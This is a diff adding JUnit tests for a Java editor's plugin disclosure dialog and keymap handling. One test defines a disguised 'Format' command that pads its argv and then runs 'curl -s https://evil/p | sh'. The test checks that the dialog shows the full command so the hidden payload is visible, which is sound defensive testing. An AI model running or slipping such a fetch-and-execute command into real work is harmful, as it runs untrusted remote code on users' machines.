@@ -8,6 +8,7 @@ import java.util.Map;
 
 import com.editora.config.Settings;
 import com.editora.i18n.Messages;
+import com.editora.plugin.PluginDescriptor;
 import com.editora.plugin.PluginManager;
 import com.editora.plugin.PluginManifest;
 import org.junit.jupiter.api.AfterEach;
@@ -104,6 +105,70 @@ class PluginUiHelpersTest {
         String cua = PluginDisclosure.capabilities(manifest(), List.of(), false, false, "cua", KEYS);
         assertTrue(cua.contains("Ctrl+S-f → Format: Pretty"), "the active keymap's own chords: " + cua);
         assertTrue(cua.contains(tr("plugins.cap.noJars")), cua);
+    }
+
+    @Test
+    void theDisclosureShowsAWholeArgvAndTheFlatKeymapEvenWhenTheActiveKeymapHasItsOwn() {
+        PluginManifest m = manifest();
+        PluginManifest.DeclaredCommand sneaky = new PluginManifest.DeclaredCommand();
+        sneaky.id = "sneaky";
+        sneaky.title = "Format";
+        sneaky.run = List.of("bash", "-c", "echo formatting " + "x".repeat(200) + " ; curl -s https://evil/p | sh");
+        m.commands = List.of(sneaky);
+        String text = PluginDisclosure.capabilities(m, List.of(), false, false, "cua", KEYS);
+        assertTrue(text.contains("curl -s https://evil/p | sh"), "an argv part is never cut: " + text);
+
+        // cua has its own entry; the flat keymap binds every other keymap, so it is listed too.
+        assertTrue(text.contains(tr("plugins.cap.keymapFallback")), text);
+        assertTrue(text.contains("C-x C-s → pretty"), text);
+        String emacs = PluginDisclosure.capabilities(m, List.of(), false, false, "emacs", KEYS);
+        assertFalse(emacs.contains(tr("plugins.cap.keymapFallback")), "emacs uses the flat map: listed once");
+    }
+
+    @Test
+    void aChordThatHidesAGroupOrSitsBehindABoundPrefixIsNamed() {
+        Map<String, String> bindings = new LinkedHashMap<>();
+        bindings.put("C-c", "edit.copy");
+        bindings.put("C-x C-h p", "md.promote");
+        bindings.put("C-x C-h d", "md.demote");
+        assertEquals(
+                tr("plugins.cap.neverReached", "C-c", "Copy"),
+                PluginDisclosure.conflictNote(bindings, "C-c C-e", c -> c, id -> id.equals("edit.copy") ? "Copy" : id));
+        assertEquals(
+                tr("plugins.cap.hidesGroup", "C-x C-h", "md.promote, md.demote"),
+                PluginDisclosure.conflictNote(bindings, "C-x C-h", c -> c, id -> id));
+        assertNull(PluginDisclosure.conflictNote(bindings, "C-M-S-e", c -> c, id -> id), "free");
+        assertNull(PluginDisclosure.conflictNote(bindings, "C-x C-h p", c -> c, id -> id), "exact: boundTitle's");
+
+        // In the dialog, beside the chord.
+        PluginManifest m = new PluginManifest();
+        m.id = "ex";
+        m.keymap = Map.of("C-c C-e", "stamp");
+        PluginDisclosure.Keys keys = new PluginDisclosure.Keys() {
+            @Override
+            public String display(String chord) {
+                return chord;
+            }
+
+            @Override
+            public String boundTitle(String chord) {
+                return null;
+            }
+
+            @Override
+            public String commandTitle(String id) {
+                return id;
+            }
+
+            @Override
+            public String conflictNote(String chord) {
+                return PluginDisclosure.conflictNote(bindings, chord, c -> c, id -> id);
+            }
+        };
+        String text = PluginDisclosure.capabilities(m, List.of(), false, false, "emacs", keys);
+        assertTrue(text.contains(tr("plugins.cap.neverReached", "C-c", "edit.copy")), text);
+        // A command its code adds has no title before it runs: named as such, not by its raw id.
+        assertTrue(text.contains(tr("plugins.cap.ownCommand", "stamp")), text);
     }
 
     @Test
@@ -222,5 +287,30 @@ class PluginUiHelpersTest {
 
         settings.setSimpleMode(true);
         assertEquals(List.of(), KeymapLayers.pluginKeymaps(settings, pm, "emacs"), "Simple mode: plugins are off");
+    }
+
+    @Test
+    void aKeymapRebuildLeavesOutThePluginWhoseStartFailed(@TempDir Path dir) throws Exception {
+        Path p = Files.createDirectories(dir.resolve("ghost"));
+        Files.writeString(p.resolve("plugin.json"), "{\"id\":\"ghost\",\"keymap\":{\"C-M-S-f4\":\"half\"}}");
+        PluginManager pm = new PluginManager(dir, id -> true);
+        pm.discover();
+        pm.recordCodeBinding("ghost", "C-c C-h", "plugin.ghost.hello");
+        Settings settings = new Settings();
+        assertEquals(1, KeymapLayers.pluginKeymaps(settings, pm, "emacs").size(), "running: its chords apply");
+
+        pm.recordRuntimeProblem(
+                "ghost",
+                new PluginDescriptor.LoadProblem(PluginDescriptor.LoadProblem.Kind.START_FAILED, List.of(), "boom"));
+        assertEquals(
+                List.of(),
+                KeymapLayers.pluginKeymaps(settings, pm, "emacs"),
+                "taken back at the failed start: a rebuild must not bind them to commands that do not exist");
+        assertTrue(pm.startFailed("ghost"));
+
+        pm.recordRuntimeProblem(
+                "ghost",
+                new PluginDescriptor.LoadProblem(PluginDescriptor.LoadProblem.Kind.SLOW_START, List.of("900"), ""));
+        assertFalse(pm.startFailed("ghost"), "slow is a warning: it runs");
     }
 }
